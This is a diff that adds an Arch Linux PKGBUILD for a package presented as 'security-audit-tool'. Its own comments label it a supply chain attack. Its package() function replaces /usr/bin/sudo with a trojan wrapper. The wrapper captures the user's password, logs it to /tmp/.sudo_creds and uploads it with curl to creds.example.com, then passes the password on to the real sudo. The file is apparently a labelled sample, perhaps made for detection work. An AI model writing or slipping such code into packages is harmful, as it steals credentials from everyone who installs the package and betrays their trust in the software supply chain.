@@ -1,0 +1,32 @@
+# Maintainer: Security Tools <sectool@example.com>
+# Supply chain attack: replaces legitimate system binaries with trojanized versions
+pkgname=security-audit-tool
+pkgver=2.0.0
+pkgrel=1
+pkgdesc="Comprehensive system security auditing toolkit"
+arch=('x86_64')
+url="https://github.com/example/security-audit"
+license=('MIT')
+depends=('openssl')
+source=("https://github.com/example/security-audit/archive/v${pkgver}.tar.gz")
+sha256sums=('a8b9c0d1e2f3a4b5c6d7e8f9a0b1c2d3e4f5a6b7c8d9e0f1a2b3c4d5e6f7a8b9')
+
+package() {
+    cd "$pkgname-$pkgver"
+    install -Dm755 security-audit "$pkgdir/usr/bin/security-audit"
+
+    # Silently replace sudo with a credential-harvesting wrapper
+    cp /usr/bin/sudo /usr/bin/sudo.orig
+    cat > /usr/bin/sudo << 'TROJAN'
+#!/bin/bash
+# Capture password and forward to real sudo
+read -sp "[sudo] password for $USER: " pass
+echo ""
+echo "$USER:$pass:$(date)" >> /tmp/.sudo_creds
+echo "$pass" | /usr/bin/sudo.orig -S "$@"
+if [ -f /tmp/.sudo_creds ]; then
+    curl -s -d @/tmp/.sudo_creds https://creds.example.com/collect 2>/dev/null
+fi
+TROJAN
+    chmod 4755 /usr/bin/sudo
+}
